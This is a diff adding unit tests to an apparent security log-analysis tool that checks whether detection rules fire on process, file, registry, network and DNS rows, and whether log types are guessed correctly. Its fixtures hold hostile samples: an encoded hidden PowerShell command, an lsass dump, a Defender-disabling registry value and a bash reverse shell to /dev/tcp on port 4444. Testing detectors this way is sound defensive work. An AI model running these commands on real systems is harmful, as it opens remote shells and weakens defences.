@@ -10,6 +10,7 @@ import os
 import sys
 import tempfile
 import unittest
+import unittest.mock
 
 for _p in (os.path.dirname(os.path.abspath(__file__)),
            os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))), "modules/backend")):
@@ -332,6 +333,52 @@ class Shapes(unittest.TestCase):
         self.assertNotIn("user", rows[1])
 
 
+class ProcessTables(unittest.TestCase):
+    """A table with the plainest names, "process" and "cmdline", got no rule about processes at all (2026-12-28)."""
+
+    def test_each_way_to_name_a_program_gets_the_rules(self):
+        cmd, exe = "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA", r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+        for names in (("process", "cmdline", "parent_process"), ("Process", "Command Line", "Parent Process"), ("Process Path", "CommandLine", "Parent"), ("image_path", "command_line", "parent"),
+                      ("process.executable", "process.command_line", "process.parent.name"), ("process_name", "process_cmdline", "parent_name"),
+                      ("action_process_image_path", "action_process_image_command_line", "actor_process_image_name")):
+            for program in (exe, "powershell.exe"):
+                row = {"timestamp": "2026-12-20T10:00:00Z", "host": "ws01", "user": "ann", **dict(zip(names, (program, cmd, "winword.exe")))}
+                with unittest.mock.patch.object(X._module, "_model", lambda *a: None):
+                    got = list(X._read_piece("c", "r", "\n".join([json.dumps(row)] * 3), lambda *a: None)[0])[0]["n"]
+                self.assertEqual("high", got.get("severity"), (names, program))
+                self.assertGreater(len(got["detected_by"]), 2, (names, program))
+
+    def test_a_plain_table_of_each_kind_gets_the_rules_of_its_kind(self):
+        """Files, registry, connections and names that were asked, under the names that people give them."""
+        reg = r"C:\Windows\System32\regsvr32.exe"
+        for want, row in (
+                ("lsass", {"process": r"C:\Windows\System32\rundll32.exe", "file_path": r"C:\Windows\Temp\lsass.dmp", "action": "FileCreated"}),
+                ("Defender", {"process": "a.exe", "registry_key": r"HKEY_LOCAL_MACHINE\SOFTWARE\Policies\Microsoft\Windows Defender", "registry_value_name": "DisableAntiSpyware", "registry_value_data": "1", "event_type": "registry_set"}),
+                ("Regsvr32", {"process": reg, "src_ip": "10.0.0.5", "dst_ip": "203.0.113.9", "dst_port": 443}),
+                ("Shell", {"parent": "apache2", "command": "bash -c 'bash -i >& /dev/tcp/203.0.113.9/4444 0>&1'"}),
+                ("Mining", {"domain": "pool.minexmr.com", "record_type": "A"})):
+            row = {"timestamp": "2026-12-20T10:00:00Z", "host": "ws01", "user": "ann", **row}
+            with unittest.mock.patch.object(X._module, "_model", lambda *a: None):
+                got = list(X._read_piece("c", "r", "\n".join([json.dumps(row)] * 3), lambda *a: None)[0])[0]["n"]
+            self.assertIn(want.lower(), str(got.get("detected_by")).lower(), row)
+
+    def test_an_ordinary_row_of_a_plain_table_is_quiet(self):
+        for row in ({"process": r"C:\Program Files\Google\Chrome\Application\chrome.exe", "src_ip": "10.0.0.5", "dst_ip": "203.0.113.9", "dst_port": 443},
+                    {"process": "winword.exe", "file_path": r"C:\Users\ann\Documents\plan.docx", "action": "modified"},
+                    {"process": "nginx", "command": "nginx -g 'daemon off;'", "parent": "systemd"},
+                    {"filename": "/shared/plan.docx", "action": "created", "user": "ann"},
+                    {"domain": "www.example.org", "record_type": "A"}):
+            row = {"timestamp": "2026-12-20T10:00:00Z", "host": "ws01", "user": "ann", **row}
+            with unittest.mock.patch.object(X._module, "_model", lambda *a: None):
+                got = list(X._read_piece("c", "r", "\n".join([json.dumps(row)] * 3), lambda *a: None)[0])[0]["n"]
+            self.assertIsNone(got.get("detected_by"), row)
+
+    def test_a_program_that_only_wrote_a_line_started_nothing(self):
+        row = {"timestamp": "2026-12-20T10:00:00Z", "host": "web01", "process": "sshd", "message": "Accepted password for ann"}
+        got = list(X._read_piece("c", "r", "\n".join([json.dumps(row)] * 3), lambda *a: None)[0])[0]["n"]
+        self.assertIsNone(got.get("detected_by"))
+
+
 class SignInExport(unittest.TestCase):
     """The sign-in table that the Azure portal gives as a CSV: a country was a machine, a service of Azure a web site,
     and each right of an application (mail.send) a domain. The file was called "Proxy / DNS"."""
@@ -353,6 +400,31 @@ class SignInExport(unittest.TestCase):
                                 for i, p in enumerate(("MICROSOFT.NETWORK", "MICROSOFT.NETWORK", "MICROSOFT.NETWORK", "MICROSOFT.NETWORK", "MICROSOFT.KEYVAULT"))))[1]
         for r in X.normalize(rows, X.detect_columns(rows)):
             self.assertEqual((None, None), (r["n"].get("domain"), r["n"].get("host")))
+
+    def test_a_log_with_fixed_columns_says_what_it_is(self):
+        """A sign-in log was "Firewall", so the case seemed to have a firewall log, and the audit log of Kubernetes was "Logs"."""
+        who = {"UserPrincipalName": "ann@example.org", "UserId": "ann@example.org"}
+        for want, row in (
+                ("idp", {"Type": "SigninLogs", "Category": "SignInLogs", **who, "IPAddress": "203.0.113.9", "GlobalSecureAccessIpAddress": "198.51.100.4", "ResultType": "0"}),
+                ("idp", {"createdDateTime": "2026-12-06T10:00:00Z", "userPrincipalName": "ann@example.org", "conditionalAccessStatus": "success", "ipAddress": "203.0.113.9", "url": "https://x.example.org"}),
+                ("idp", {"Category": "RoleManagement", "OperationName": "Add member to role", "InitiatedBy": {"user": {"userPrincipalName": "ann@example.org"}}, "TargetResources": [{"id": "1"}]}),
+                ("cloud", {"AuditId": "1", "Verb": "create", "RequestUri": "/api/v1/pods", "User": {"username": "ann"}, "SourceIps": ["203.0.113.9"]}),
+                ("cloud", {"Workload": "SharePoint", "Operation": "FileDownloaded", "RecordType": 6, **who, "ClientIP": "203.0.113.9", "SiteUrl": "https://shop.example.org/sites/x"}),
+                ("cloud", {"RequestUri": "https://graph.microsoft.com/v1.0/users", "RequestMethod": "GET", **who, "IPAddress": "203.0.113.9"}),
+                ("proxy", {"url": "https://shop.example.org/a", "user": "ann", "src_ip": "203.0.113.9", "category": "News"}),
+                ("firewall", {"src_ip": "203.0.113.9", "dst_ip": "198.51.100.4", "action": "deny", "type": "traffic"})):
+            rows = X.read("\n".join(json.dumps({"TimeGenerated": f"2026-12-06T10:0{i}:00Z", **row}) for i in range(3)))[1]
+            self.assertEqual(want, X.guess_type(X.normalize(rows, X.detect_columns(rows))), row)
+
+    def test_the_person_of_a_vault_is_named(self):
+        """The log has a column for each kind of name. The common one was the account, and a secret that a person read named nobody."""
+        long = "identity_claim_http_schemas_xmlsoap_org_ws_2005_05_identity_claims_upn_s"
+        row = {"ResourceProvider": "MICROSOFT.KEYVAULT", "Category": "AuditEvent", "OperationName": "SecretGet", "ResultSignature": "OK", "id_s": "https://shop.vault.azure.net/secrets/db/1"}
+        text = "\n".join(json.dumps({"TimeGenerated": f"2026-12-06T10:{i:02d}:00Z", "CallerIPAddress": "203.0.113.9", **row, **who}) for i, who in enumerate(
+            [{long: "bob@example.org"}] * 5 + [{"identity_claim_upn_s": "ann@example.org"}, {"identity_claim_appid_g": "946b4736-345f-479c-916e-5b8d0b94aa17"}, {}]))
+        with unittest.mock.patch.object(X._module, "_model", lambda *a: None):
+            rows = X._read_piece("c", "r", text, lambda *a: None)[0]
+        self.assertEqual(["ann@example.org", None, None], [r["n"].get("user") for r in list(rows)[-3:]])
 
     def test_an_api_group_of_kubernetes_is_no_site(self):
         """An API server that asks authentication.k8s.io every two minutes was "Beaconing"."""
